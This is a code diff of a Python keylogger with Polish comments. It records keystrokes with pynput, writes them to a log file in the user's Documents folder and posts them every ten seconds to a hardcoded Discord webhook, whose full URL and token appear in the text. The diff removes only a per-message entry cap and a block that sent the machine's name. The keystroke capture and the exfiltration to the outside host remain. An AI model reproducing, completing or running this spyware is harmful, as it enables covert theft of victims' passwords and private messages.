@@ -7,14 +7,12 @@ from pynput import keyboard
 import requests
 import sys
 from datetime import datetime
-import platform
 
 # === Ustawienia ===
 WEBHOOK_URL = "https://discord.com/api/webhooks/1360942792540684438/8GkVbhnI8fPO6c8yeYN59KLuNAvCem_-50Bef334UkPn_gMrYMA0DWd3RxyliUPq6R8L"
 SEND_INTERVAL = 10  # sekundy
 RUN_DURATION = 300  # 5 minut (5 minut)
 MAX_MESSAGE_LENGTH = 1900  # Maksymalna długość wiadomości Discorda
-MAX_ENTRIES_PER_MESSAGE = 50  # Maksymalna liczba wpisów na jednej wiadomości
 
 # === Ścieżka do pliku logów ===
 log_file_path = os.path.join(os.path.expanduser("~"), "Documents", "keylog.txt")
@@ -58,13 +56,6 @@ def send_log():
                 # Dodanie liczbę backspace
                 if backspace_count > 0:
                     log_content += f"\n[Key.backspace] = {backspace_count} razy"
-                # Ograniczenie liczby wpisów na wiadomość
-                if len(key_log) > MAX_ENTRIES_PER_MESSAGE:
-                    log_content = "\n".join(key_log[:MAX_ENTRIES_PER_MESSAGE])
-                    key_log = key_log[MAX_ENTRIES_PER_MESSAGE:]
-                # Dodanie informacji o systemie
-                system_info = f"```System Information:\nUsername: {platform.node()}\nComputer Name: {platform.uname().node}```"
-                log_content = f"{system_info}\n\n{log_content}"
                 # Dzielenie logów na mniejsze fragmenty, jeśli są za długie
                 while log_content:
                     message = log_content[:MAX_MESSAGE_LENGTH]
